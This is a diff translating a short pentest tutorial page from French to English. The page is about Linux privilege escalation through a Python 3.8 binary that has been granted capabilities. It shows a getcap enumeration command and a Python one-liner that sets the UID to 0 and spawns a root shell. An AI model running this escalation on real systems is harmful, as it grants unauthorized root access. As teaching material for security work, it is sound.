@@ -2,13 +2,13 @@
 icon: user-lock
 ---
 
-# Capacités (Python3.8) - Élévation de privilèges Linux
+# Capabilities (Python3.8) - Linux Privilege Escalation
 
-### Vulnérabilité Capacités Python3.8
+##Vulnerability Capabilities Python3.8
 
-#### Filtrage des **capacités** :
+#### Filtering **capabilities**:
 
-Si nous filtrons par les capacités, Python 3.8 apparaît :
+If we filter through the capabilities, Python 3.8 appears:
 
 ```bash
 getcap -r / 2>/dev/null
@@ -16,7 +16,7 @@ getcap -r / 2>/dev/null
 
 <figure><img src="../../../.gitbook/assets/image (890).png" alt="" width="554"><figcaption></figcaption></figure>
 
-Nous utilisons le site web [gtfobins](https://gtfobins.github.io/#+capabilities) pour obtenir de l'aide.
+We use the [gtfobins](https://gtfobins.github.io/#+capabilities) website for help.
 
 ```bash
 python3.8 -c 'import os; os.setuid(0); os.system("/bin/sh")'
